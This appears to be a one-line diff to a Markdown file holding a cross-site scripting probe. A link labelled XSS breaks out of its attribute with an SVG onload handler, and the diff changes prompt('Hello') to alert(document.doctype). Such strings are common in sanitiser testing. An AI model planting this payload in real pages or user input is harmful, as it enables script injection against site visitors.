@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=prompt("Hello")>)
+[XSS]("><svg/onload=alert(document.doctype)>)
